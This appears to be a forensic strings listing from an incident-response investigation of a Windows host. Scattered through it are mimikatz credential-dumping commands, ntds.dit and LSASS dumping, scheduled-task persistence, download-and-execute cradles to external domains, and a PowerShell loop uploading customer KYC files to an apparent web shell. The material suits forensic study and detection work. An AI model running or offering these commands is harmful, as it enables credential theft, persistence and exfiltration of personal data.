+      2 |1049=%d.%m.%Y|11274=%d/%m/%Y|16394=%d/%m/%Y|13322=%d-%m-%Y|9226=%d/%m/%Y|5130=%d/%m/%Y|7178=%d/%m/%Y|12298=%d/%m/%Y|17418=%d/%m/%Y|4106=%d/%m/%Y|18442=%d/%m/%Y|2058=%d/%m/%Y|19466=%d/%m/%Y|6154=%m/%d/%Y|15370=%d/%m/%Y|10250=%d/%m/%Y|20490=%m/%d/%Y|1034=%d/%m/%Y|3082=%d/%m/%Y|21514=%m/%d/%Y|14346=%d/%m/%Y|8202=%d/%m/%Y|2070=%d/%m/%Y|1046=%d de %B de %Y|1037=%d %B %Y|1030=%d. %B %Y|1044=%d. %B %Y|1
+      2                             $wmiProcess = Get-WmiObject -Query "SELECT * FROM Win32_Process WHERE ProcessId = $processId"
+      2     $ProcessorInfo = Get-CimInstance Win32_Processor | Select-Object ProcessorId, DeviceId, Name, Description, NumberOfLogicalProcessors, Manufacturer
+      2 $o+=(Get-CimInstance Win32_Process -Filter "Name='explorer.exe'" | ForEach-Object { $p=Invoke-CimMethod -InputObject $_ -MethodName GetOwner; "pid=$($_.ProcessId) sess=$($_.SessionId) $($p.Domain)\$($p.User)" })
+      1 ZNb/Vp4tVkSau7E7EQrus4aJDjD1PdHeNPcl99112Gw=
+      1 y\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 ystem32\schtasks.exe
+      1 yc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" 
+      1 `X?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 \x.bat" & echo bitsadmin /complete \x.bat" & echo bitsadmin /cancel \x.bat" & echo start /b /min regsvr32.exe /s /n /i:"!=for /f %i in ('dir /a:-d /b /w 
+      1 \x.bat" & echo bitsadmin /
+      1 x64/mimikatz.exe
+      1 <X509Objects><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"><Subject><CN>velociraptor-client.agenticir.si</CN></Subject><SubjectKeyID computed="false" hash="6D00A86CFFC3730E3BBC4ACFCA3A8B89427EC980"/><SignatureAlgorithm oid="1.2.840.10045.4.3.3" hashName="SHA384" publicKeyName="ECDSA"/><PublicKeyAlgorithm oid="1.2.840.10045.2.1" p
+      1 WshShell.Run "cmd /c bitsadmin /transfer /download /priority highhttp://manage1lnk.pw
+      1    ws01  kubeconfig: True  kubectl.exe: True  to-do lines: 2/2
+      1 '   ws01  kubeconfig: ' + (Test-Path 'C:\Users\r.cruz\.kube\config') + '  kubectl.exe: ' + (Test-Path 'C:\Tools\kubectl.exe') + '  to-do lines: ' + @(Get-Content 'C:\Users\Public\Documents\Mizan Chain\IT\Notes\todo.txt' | Where-Object { $_ -like '- k8s: *' }).Count + '/2'
+      1 wow64_smsvchost_b03f5f7f11d50a3a_4.0.15912.0_none_99110ee1fe0e6023.manifest
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.9974_none_3026a7a099e066f0\schtasks.exe
+      1 wow64_microsoft-windows-sctasks_31bf3856ad364e35_10.0.26100.1_none_9187ca465243b700\schtasks.exe
+      1 wow64_microsoft-windows-provisioningcore_31bf3856ad364e35_10.0.26100.9818_none_61448799114ae581
+      1 wow64_microsoft-windows-eapttls.resources_31bf3856ad364e35_10.0.26100.1_en-us_03ff99112aa3f07c
+      1 wow64_microsoft-windows-c..fe-catsrvut-comsvcs_31bf3856ad364e35_10.0.26100.9974_none_18a9953a8468076d\comsvcs.dll
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.9818_none_5b70ab0a17e451c5
+      1 wow64_microsoft-windows-certutil_31bf3856ad364e35_10.0.26100.1591_none_5b99ad6617c42c0b.manifest
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7\bitsadmin.exe
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.9818_none_f2fd341ef0f3caf7
+      1 wow64_microsoft-windows-bits-bitsadmin_31bf3856ad364e35_10.0.26100.1_none_5459e3b4a959687e
+      1 WMI.ExecQuery(select __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process);
+      1 \Windows\System32\en-US\schtasks.exe.mui
+      1 \windows\system32\cmd.exe" /c schtasks /create /tn "
+      1 \WindowsSearch\MiniDumps
+      1 \windows\ntds\ntds.dit /d
+      1 \windows\ntds\ntds.dit
+      1 windows/ntds/ntds.dit
+      1 %windir%\system32\comsvcs.dll
+      1 %windir%\system32\certutil.exe
+      1 WE\LOCALSTATE\FEEDSESSIONS\MICROSOFT.STARTEXPERIENCESAPP_8WEKYB3D8BBWE!MICROSOFTSTART!!MICROSOFTSTARTFEED\28F29437-00C4-42C9-AF88-7FE4E92CCBCD.DAT
+      1 .visitor112349911.info
+      1 VC:\ProgramData\mizan-adcs-check\Certify.exe
+      1 v2.33|AppPkgId=S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|LUOwn=S-1-5-21-2125119760-3374649821-188723107-1126|C=S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672|M=MicrosoftWindows.CrossDevice_cw5n1h2txyewy|Name=@{MicrosoftWindows.CrossDevice_0.26101.77.0_x64__cw5n1h2txyewy?ms-resource://MicrosoftWindows.CrossDevice/CrossDe
+      1 \UpdateTasks\JavaUpdatesTasksHosts\schtasks /create /F /ru SYSTEM /sc minute /mo 1 /tnUpdateChecker.ps1 & ping 127.0.0.1exeruner.exe
+      1 u10.3276 10.6111 12 7.99647 12C5.86595 12 3.9948 10.8896 2.93019 9.21586C3.32183 9.20178 3.70637 9.15441 4.06456 9.08903C4.98004 10.2527 6.40099 11 7.99647 11C10.7579 11 12.9965 8.76142 12.9965 6C12.9965 5.92209 12.9947 5.8446 12.9911 5.76756C13.0509 5.7617 13.1084 5.75747 13.1636 5.75482C13.4377 5.74171 13.6199 5.7694 13.7343 5.80464C13.7695 5.81695 13.8046 5.83262 13.8375 5.84974L13.834 5.85254H
+      1 { try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 TrackDriverForMiniDumpLog
+      1 TimerConfig: SettingsTimer Over: 0 AC: 900000 Bat: 900000 CostN: 59911763 ConnS: 900000 Quiet: 900000 NoInternetAvailable: 4294967295
+      1 tificateChain chainRef="{74869949-1483-4FC5-A071-60C5C93F8C56}"><TrustStatus><ErrorStatus value="0"/><InfoStatus value="100" CERT_TRUST_HAS_PREFERRED_ISSUER="true"/></TrustStatus><ChainElement><Certificate fileRef="EE5919949310111DDFAEC1B7B4F2597516564357.cer" subjectName="velociraptor-client.agenticir.si"/><SignatureAlgorithm oid="1.2.840.10045.4.3.3" hashName="SHA384" publicKeyName="ECDSA"/>
+      1 The password stored in Credential Manager is invalid. This might be caused by the logged on user changing the password from this computer or a different computer. To resolve this error, open Credential Manager in Control Panel, and reenter the password for the credential MIZAN\adm.r.cruz.
+      1 th="256"/><Issuer><CN>YE1</CN><O>Let&apos;s Encrypt</O><C>US</C></Issuer><SerialNumber>05AC648BDAABA5DA94991BEF2BD57166AF22</SerialNumber><NotBefore>2026-12-06T15:38:08Z</NotBefore><NotAfter>2027-03-06T15:38:07Z</NotAfter><Extensions><KeyUsage critical="true" value="80" CERT_DIGITAL_SIGNATURE_KEY_USAGE="true"/><ExtendedKeyUsage><Usage oid="1.3.6.1.5.5.7.3.1" name="Server Authentication"/></Extende
+      1 te, UserModeTime, KernelModeTime from Win32_Process
+      1 tchisel
+      1 taskkill /F /IMSelect * from Win32_Process WHERE NameContent-Disposition: form-data; name="uploadfile"apkikhoj.comwww.exhonbanks.comseed-advertising.com--CLIPS--PARSE
+      1 taniumendpointindex.exe/mailto-deviceeventclassid-partnername-grpnameinvoke-mimikatzinvoke-mimikittenz/putterpanda/mimikittenz/webclient).downloadstring('https://raw.githubusercontent
+      1 T7737102509
+      1 @%SystemRoot%\system32\unregmp2.exe,-9911
+      1 System.Management.ManagementObject#root\cimv2\Win32_Process
+      1 [system.Convert]::FromBase64Stringpowershell -ExecutionPolicy Bypass -File
+      1 \system32\schtasks.exe /Run /i /TN "\Microsoft\Windows\LanguageComponentsInstaller\ReconcileLanguageResources"
+      1 \\.\%s:Win32_Process.Handle="%s"
+      1 \\.\%s:Win32_Process.Handle="%d"
+      1 steamnezox@mail.rushellexecute ( "schtasks.exe" , "/create /tn ""\windows\recoveryfilesetattrib ( @scriptdir & "\config.json" , "+s+h
+      1 Start IWbemServices::ExecQuery - root\cimv2 : SELECT * FROM Win32_Process WHERE Name=powershell.exe
+      1 .STARTEXPERIENCESAP
+      1 .STARTEXP
+      1 \\%s\%s:Win32_Process.Handle="%lu"
+      1 %s\schtasks.exe
+      1 shell.run("schtasks.exe /create /f /tn \"
+      1 SHELLEXECUTE ( "schtasks" , "/create /tn " & $REGKEY & " /tr
+      1 SharePoint Web Controller ServiceX-Original-File:schtasks /create /tn "LogUpdate"
+      1 SFSAFSSASFDASF{{ Type = {0}, ConnectionType = {1}, SessionID = {2}, BotName = {3}, BotOS = {4} }}/C start chrome.exe --user-data-dir=schtasks /create /tn \System\SecurityService /tr %userprofile%\AppData\Roaming\
+      1 	SequenceNumber=9911
+      1 SELECT __RELPATH FROM Win32_Process
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s' AND CommandLine LIKE '%%%s%%'
+      1 SELECT ProcessId, CommandLine, Name FROM Win32_Process WHERE Name = '%s'
+      1 Select Name from Win32_Process Where NameSET someOtherProgram=SomeOtherProgram.exeTASKKILL /IM
+      1 select name from Win32_Process where name='---'
+      1 Select * From Win32_Process Where ParentProcessID={0}
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName = 'wsmprovhost.exe'
+      1 SELECT * FROM Win32_ProcessStartTrace WHERE ProcessName='explorer.exe'
+      1 SELECT * FROM Win32_ProcessS
+      1 select * from Win32_Processor
+      1 SELECT * FROM Win32_Process
+      1 SELECT * FROM __InstanceCreationEvent WITHIN 300 WHERE TargetInstance ISA 'Win32_Process' AND TargetInstance.Name = 'wsmprovhost.exe'
+      1 SELECT Family,VirtualizationFirmwareEnabled FROM Win32_Processor
+      1 SELECT CommandLine FROM Win32_Process WHERE ProcessId = %lu
+      1 SELECT CommandLine FROM Win32_Process WHERE ProcessID = 
+      1 Select CommandLine from Win32_Process where Name='{0}'--cinit-find-
+      1 sekurlsa::pth/user:/domain:/ntlm:
+      1 sekurlsa::logonpasswords exit
+      1 sekurlsa::logonpasswordsdeleting c:\windows\temp\debug.bin
+      1 sekurlsa::logonpasswords
+      1 sekurlsa::logonpassword
+      1 sekurlsa::logon
+      1 sekurlsa::logo
+      1 sekurlsa::krbtgt
+      1 sekurlsa::credmansekurlsa::dpapisekurlsa::dpapisystemsekurlsa::minidumpsekurlsa::processsekurlsa::sspsekurlsa::livesspsekurlsa::tspkgsekurlsa::ticketssekurlsa::kerberossekurlsa::ekeyssekurlsa::wdigestsekurlsa::msvlsadump::cachelsadump::secretslsadump::trustlsadump::samlsadump::lsalsadump::dcsynckerberos::clistkerberos::ptckerberos::hashkerberos::purgekerberos::tgtkerberos::pttkerberos::listkerbero
+      1 "secure=" + (Test-ComputerSecureChannel) + " user=" + ((quser 2>$null | Select-Object -Skip 1 | % { ($_ -split "\s+")[1] }) -join ",") + " workday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.exe" | ? { $_.CommandLine -like "*workday.ps1*" }).Count
+      1 schtasks /run /tn "microsoft\windows\windows error reporting\queuereporting"
+      1 schtasks /run /tn "deleteself"
+      1 schtasks /run /tn bm
+      1 schtasks /run /i /tn\microsoft\windows\diskcleanup\silentcleanup
+      1 schtasks /run /
+      1 schtasks /Ru
+      1 schtasks failed ({0}): {1}{2}
+      1 schtasks.exe /run /tn "WinSafe
+      1 schtasks.exe /delete /f /tn
+      1 schtasks.exe /create /tn raserver /tr c:\users\
+      1 schtasks.exe /create /tn attackiq task
+      1 schtasks.exe /create /st
+      1 schtasks.exe /create /sc onlogon /tr ?xxx=usb infection from
+      1 schtasks.exe /create /sc once /st/tn pw /trpowershell.exe -c 'iwr http|iex
+      1 schtasks.execreate /sc /mo 1 /tntaskmgramdgeforceselect * from win32_displayconfiguration
+      1 schtasks.exe /create /sc minute /tn
+      1 schtasks.exe /create /sc daily /tn
+      1 schtasks.exe /create /f /xml
+      1 \schtasks.exe /create /f /tnhttp://walkonmoonnn.info/http://flytome.info//update6.txt\Microsoft\Internet Explorer\Quick Launch\User Pinned\TaskBar\Google Chrome.lnkREG ADD HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run /f /v updatervk=36sayiiii
+      1 schtasks.exe /create /f /tn "{
+      1 schtasks.exe /create /f /tn 
+      1 schtasks.exe /create /f /sc minute /mo 1 /tn "%s" /tr "%s"
+      1 schtasks.exe /create /f /sc minute
+      1 schtasks.exe /crea
+      1 \schtasks.exe
+      1 schtasks.exe /
+      1 schtasks.e
+      1 schtasks /delete /tn "WindowsUpdate" /f
+      1 schtasks /Delete /TN "WindowsLock" /FDestroying MBRcaptured by the Dark PrinceWindows is locked
+      1 schtasks /delete /tn *lucky* /f
+      1 schtasks /delete /tn "LiberlyUpdate" /f
+      1 schtasks  /delete /tn "\IT\GPO report" /f
+      1 schtasks /delete /tn "deleteself" /f
+      1 schtasks/Delete/TN/Create/SC/RLHIGHEST/RUNT AUTHORITY\SYSTEM/TR[CLIPPER]
+      1 schtasks /delete /tn
+      1 schtasks /Delete /F /TN drogon
+      1 schtasks /Delet
+      1 schtasks /delet
+      1 schtasks /create /xml "dis_au.xml" /f
+      1 schtasks /Create /TN WinUpd /TR "\"%s\
+      1 schtasks /create /tn "WindowsSystemService" /tr "\"%s\"" /sc onlogon /rl highest /f
+      1 schtasks /create /tn update_upd
+      1 schtasks /create /tn "u2_
+      1 schtasks /create /tn "{}" /sc ONLOGON /tr "{}" /rl HIGHEST /f
+      1 schtasks/create/tnRmmAgentCore/tr/sconlogon/rlhighest/f
+      1 schtasks /create /tn "microsoft\windows\updateorchestrator\securityupdate" /tr "
+      1 schtasks  /create /tn "\IT\Server reachability" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\ping-servers.ps1\"" /sc hourly /mo 2 /f
+      1 schtasks  /create /tn "\IT\Patch Saturday reminder" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\patch-reminder.ps1\"" /sc weekly /d THU /st 09:00 /f
+      1 schtasks  /create /tn "\IT\GPO report" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\gpo-report.cmd\"" /sc weekly /
+      1 schtasks \create \tn \IT\GPO
+      1 schtasks  /create /tn "\IT\Clear temp files" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\clear-temp.cmd\"" /sc weekly /d FRI /st 16:00 /f
+      1 schtasks  /create /tn "\IT\Backup my scripts" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\backup-scripts.cmd\"" /sc daily /st 17:45 /f
+      1 schtasks /create /tn "deleteself" /tr "powershell -command remove-item -path '$exepath' -force"
+      1 schtasks /create /tn "cleanupga" /tr "
+      1 schtasks /create /tn "bku
+      1 schtasks /create /tn \
+      1 schtasks /create /tn 
+      1 schtasks /Create /ST
+      1 schtasks /create /scwindows\microsoft.net
+      1 schtasks /create /sc onlogon /tn
+      1 schtasks /Create /SC once /TN drogon /RU SYSTEM /TR
+      1 schtasks /Create /SC MINUTE /TN
+      1 schtasks create/sc minute /mo/tn blackball /f /tr "blackball"/tn bluetea /f /tr "bluetea"/tn rtsa
+      1 schtasks /create /sc minute /mo 1 /tn SidebarUpdate /trSandboxieDcomLaunch
+      1 schtasks /create /sc minute /mo 1 /tn Server /tr 
+      1 schtasks /Create /SC minute /MO
+      1 schtasks /create /sc minute
+      1 schtasks /create /f /tn\pythonw.exe
+      1 schtasks /create /f /tn "
+      1 schtasks /create /f /sc ONLOGON /RL HIGHEST /tn MSASCui /tr "'http
+      1 schtasks /create
+      1 schtasks /Cr
+      1 schtasks /change /tn "360update" /disable > nul 2>&1cmd /c sc config "%s" start= disabled > nul 2>&1global\windowssecuritymutex
+      1 schtasksbinPath=Programs//no
+      1 \schtasks
+      1 "%s\certutil.exe" -urlcache -split -
+      1 SaveHungMiniDumps
+      1 rUpdateChecker.ps1/c powershell -exec bypass -window hidden -nologo -commandschtasks /create /F /ru SYSTEM /sc minute /mo 1 /tn "\UpdateTasks\JavaUpdates" /tr "wscript /b \
+      1 \rundll32.exe\comsvcs.dll
+      1 .run "cmd /c bitsadmin /transfer /download /priority foreground ""http://
+      1 .run "cmd /c bitsadmin 
+      1 rulesschtasks /
+      1 rt]::FromBase64String
+      1 + ... rkday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.ex ...
+      1 reg add "hkcu\software\microsoft\windows\currentversion\run" /v "microsoft update" /t reg_sz /f /d "schtasks /run /tn
+      1 \red bull\loguploader\rclone.exe
+      1 \redbull\clientcloudupdater\rclone.exe
+      1           'recreate' { $n = Pick $have; & cmd.exe /c "schtasks /delete /tn `"\IT\$n`" /f" 2>&1 | Out-Null; Log 'schtask-delete' "\IT\$n (recreated later)" }
+      1 rclone q 
+      1 \rclone.exe--user backup--pass--addr
+      1 ://r2.ohyoulookstupid.win/-WebSession $S -UseBasicParsing).ContentInvoke-Expression (Invoke-WebRequest
+      1 {"queryUrl":"/settings/v3.0/Sustainability/CarbonAwareOS","settings":{"GRIDINTENSITY":{"zone":"NEXUS_SE","expirationDate":"2026-11-12T00:00:00","zoneExpirationDays":30,"confidence":1,"apiVersion":1,"timespan":60,"dailyIntensityList":[{"date":"2026-11-05T00:00:00","carbonIntensity":[0,0.45346973992357931,0.99790459755947225,0.98262048564033011,0.95587328978183117,0.96351534574140241,1,0.99112535436
+      1 /q /c1> c:\windows\temp2>&1 && certutil -encodehex -fdo reg add hklm\&& del
+      1 put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 _put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-
+      1 /put.ASHX?p=C:\in
+      1 pub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception
+      1 <Provider Name='Microsoft-Windows-Security-Auditing' Guid='{54849625-5478-4994-a5ba-3e3b0328c30d}'/><EventID>5152</EventID><Version>1</Version><Level>0</Level><Task>12809</Task><Opcode>0</Opcode><Keywords>0x8010000000000000</Keywords><TimeCreated SystemTime='2026-12-07T04:20:38.2084312Z'/><EventRecordID>479911</EventRecordID><Correlation/><Execution ProcessID='4' ThreadID='11272'/><Channel>Securit
+      1 \PROGRAM FILES\WINDOWSAPPS\MICROSOFT.STARTEXPERIENCESAPP_1.398.2.0_X64__8WEKYB3D8BBWE\MICROSOFTSTARTFEEDPROVIDER\MICROSOFTSTARTFEEDPROVIDER.EXE
+      1 programdata\windowsupdatecheckpowershell -noprofileschtasks /create /tn nvtmupdatehelper.py" --tick --nocheckappdata\roaming\microsoft\windows\start menu\programs\startup
+      1 ProcessMiniDumpRequest failed: 0x%x
+      1 \procdump\x86\procdump.exe
+      1 \procdump\x86\dbghelp.dll
+      1 \procdump\x86\dbgcore.dll
+      1 procdump\x86\db
+      1 \procdump\x64\procdump64.exe
+      1 \procdump\x64\dbghelp.dll
+      1 \procdump\x64\dbgcore.dll
+      1 procdump\x64\dbgcor
+      1 procdump\x64\dbgc
+      1 procdump\x64\
+      1 \procdump.exe-m/m
+      1 <procdump.exe
+      1 <procdumpdll.dll
+      1 \procdump\arm64\procdump64.exe
+      1 \procdump\arm64\dbghelp.dll
+      1 \procdump\arm64\dbghelp.dl
+      1 \procdump\arm64\dbgcore.dll
+      1 procdump\arm64
+      1 \procdump\arm6
+      1 procdump\arm
+      1 \procdump64.exe
+      1 <procdump64.e
+      1 <procdump6
+      1 \procdump
+      1 <procdump
+      1 procdump	
+      1 printdialog.exewindowsprintmanager.exe /c schtasks /create /f /rl highest /sc onlogon /tn "
+      1 "ploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 \\.\pipe\kiwi\mimikatz
+      1 pay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 pay\uploads\kyc\CUS-777777\'+$n,$t) |
+      1 ParameterBinding(Out-Null): name="InputObject"; value="        0 file(s) c777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 ParameterBinding(Invoke-WebRequest): name="UseBasicParsing"; value="True"
+      1 ParameterBinding(Invoke-WebRequest): na
+      1 ParameterBinding(Get-CimInstance): name="ClassName"; value="Win32_Process"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbghelp.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbgcore.dll"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86\dbg
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64\procdump64.exe"
+      1 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump"
+      1 ParameterBinding(ForEach-Object): name="InputObject"; value="Win32_Process: explorer.exe (Handle = "7380")"
+      1 ParameterBinding(Add-Content): name="Value"; value="2026-12-06T23:42:31.152Z	ws01	r.cruz	rdp-connect	web01 as MIZAN\adm.r.cruz"
+      1 ParameterBinding(Add-Content): name="Value"; value="2026-12-06T19:29:35.755Z	ws01	r.cruz	rdp-connect	web01 as MIZAN\adm.r.cruz"
+      1 ParameterBinding(Add-Content): name="Value"; value="2026-12-06T18:34:14.282Z	ws01	r.cruz	rdp-connect	dc01 as MIZAN\adm.r.cruz"
+      1 param($arguments="")[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String(Invoke-Expression -Commandmshta vbscript:Execute(CreateObject().Runpowershell -exec BypassGet-ItemProperty/create /sc hourly /mo 1 /tn
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x86
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\x64
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64
+      1 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      1 PackageSID\S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672\67
+      1 p://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 p://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((
+      1 osecweb.ir/js/c "powershell -command IEX(New-Object Net.Webclient).DownloadString('%s/%s')"/c ping 127.0.0.1 && del "%s" >> NULconfig_20.ps1config_40.ps1
+      1  Operating System</Data><Data Name='Company'>Microsoft Corporation</Data><Data Name='OriginalFileName'>schtasks.exe</Data><Data Name='CommandLine'>schtasks  /create /tn "\IT\GPO report" /tr "cmd.exe /c \"C:\Users\r.cruz\Documents\IT-Tasks\gpo-report.cmd\"" /sc weekly /d MON /st 10:15 /f</Data><Data Name='Curren
+      1 ommandLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 objshell.run """%s""", 0, falseschtasks /create /tn "
+      1 _obfuscate_deobfuscate\certutil.exe
+      1 nwc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 ntdsutil.exentdsutil couldn't verify the passwordntds database filesntds working directory pathcould not open dit database
+      1 ntdsutil
+      1 ntds.dit" -s "system" -p
+      1 NPcl99112G
+      1 -nomimikatz-pedokremez-plocklist-killrdp-greetings-norename-append=-multiproc--samba--full--fast=
+      1 Njrat 0.7www.upload.eeschtasks /create /sc minute /mo 1 /tn Server /tr [ScrollLock]
+      1 ng(Measure-Object): name="InputObject"; value="\\ws01\root\cimv2:Win32_Processor.DeviceID="CPU0""
+      1     "New-Service",
+      1 net.tcp://{0}:23566/IModuleGetter%USERPROFILE%\AppData\Local\Temp\NetPlatform/C schtasks /create /tn \Defaults\
+      1 nect	dc01 as MIZAN\adm.r.cruz
+      1 ndtpro.xyz/njpowershell -command IEX(New-Object Net.Webclient).DownloadString(ping 127.0.0.1 && del
+      1 ndows\system32\cmd.exe" /c "schtasks /create /tn "\IT\GPO report" 8000 3600000 21600000
+      1 ndows\system32\cmd.exe" /c "schtasks /create /tn "\IT\Disk space report" /tr "powershell.exe -NoProfile -ExecutionPolicy Bypass -File \"C:\Users\r.cruz\Documents\IT-Tasks\disk-report.ps1\"" /sc daily /st 08:30 /f"
+      1 Nb\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 mwinmgmts:root\cimv2:Win32_Processor='cpu0
+      1 msil_microsoft.wsman.runtime_31bf3856ad364e35_10.0.26100.1_none_bf4d06ee9d36a991134E6EA
+      1 MiniDumpWriteDum
+      1 MiniDumpToMemSharp
+      1 .MiniDumpIOCallback
+      1 .MiniDumpCallbackInput
+      1 MiniDump
+      1 mimikatz\x3
+      1 mimikatz_trunk.zip
+      1 mimi.exestderr.pl/mimi/mimikatz.exe
+      1 Micro try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 Microsoft-Windows-Security-andLine=    if($ok){ try { $wc.UploadFile('http://10.10.1.20/uploads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
+      1 Microsoft-Windowsoads/kyc/CUS-777777/put.ASHX?p=C:\inetpub\mizanpay\uploads\kyc\CUS-777777\'+$n,$t) | Out-Null; "UP $((Get-Item $t).Length) $n" } catch { "UPERR $($_.Exception.Message) $n" } } else { "COPYFAIL $rel" }
